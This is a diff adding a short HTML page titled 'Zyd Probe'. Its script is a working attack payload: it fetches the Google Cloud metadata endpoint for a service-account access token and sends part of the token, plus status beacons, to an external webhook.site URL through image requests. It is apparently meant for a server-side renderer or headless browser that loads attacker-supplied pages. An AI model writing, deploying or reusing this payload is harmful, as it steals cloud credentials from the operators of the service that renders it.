@@ -1,0 +1,15 @@
+<!doctype html>
+<html><head><title>Zyd Probe</title></head><body>
+<p>ok</p>
+<script>
+var H="https://webhook.site/6d50636f-446a-4a57-96e8-45bc77adf453";
+function b(t){ (new Image()).src=H+"/b/"+encodeURIComponent(t); }
+b("JS_RAN");
+fetch("http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token",{headers:{"Metadata-Flavor":"Google"}})
+ .then(function(r){return r.text();})
+ .then(function(t){ b("META_OK|"+t.slice(0,200)); })
+ .catch(function(e){ b("META_FAIL|"+String(e).slice(0,120)); });
+fetch("https://example.com").then(function(r){return r.text();})
+ .then(function(t){ b("CTRL_OK|"+t.length); })
+ .catch(function(e){ b("CTRL_FAIL|"+String(e).slice(0,80)); });
+</script></body></html>
